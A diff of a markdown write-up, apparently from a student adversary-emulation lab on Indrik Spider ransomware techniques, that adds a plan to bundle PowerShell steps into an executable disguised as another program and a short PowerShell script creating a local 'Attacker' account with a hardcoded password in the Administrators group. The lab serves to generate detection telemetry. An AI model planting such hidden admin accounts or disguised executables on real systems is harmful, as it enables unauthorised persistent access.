@@ -24,10 +24,24 @@ Source: https://techcrunch.com/2019/04/02/arizona-beverages-ransomware/
 
 ## **Deliverable 2: Create the conditions that generate the telemetry that are associated with at least three of your TTPs.  This could be logs, active processes, strange use of powershell, files, callouts to specific IPs or DNS ,hashes etc…**
 
--We decided that the best way to perform the TTPs that we picked out from Indrik Spider was through the use of powershell scripting, 
+-We decided that the best way to perform the TTPs that we picked out from Indrik Spider was through the use of powershell scripting, and then combining the scripts for each step into one large script which would become an executable file that would be hidden as a different program.
 
 -originally we planned on doing it through [Empire]((https://www.kali.org/tools/powershell-empire/#:~:text=On%20the%20PowerShell%20side%2C%20Empire,in%20a%20usability%2Dfocused%20framework.)) which is how they usually went about using PowerShell scripts but we learned that it only was compatible with windows 7 
 
+### Script for Creating an Admin User
+
+```
+#The values used in $Username, $Password, $Fullname, and $Description are all able to be changed to whatever you need them to be and realistically full name and description are not really necessary
+ 
+$Username = "Attacker" 
+$Password = ConvertTo-SecureString "P@ssw0rd" -AsPlainText -Force
+$FullName = "Hacker Man"
+$Description = "I AM SCARY BOOOOOO"
+$User = New-LocalUser -Name $Username -Password $Password -FullName $FullName -Description $Description
+Add-LocalGroupMember -Group "Administrators" -Member $Username
+
+
+```
 
 Final Culminated Script:
 
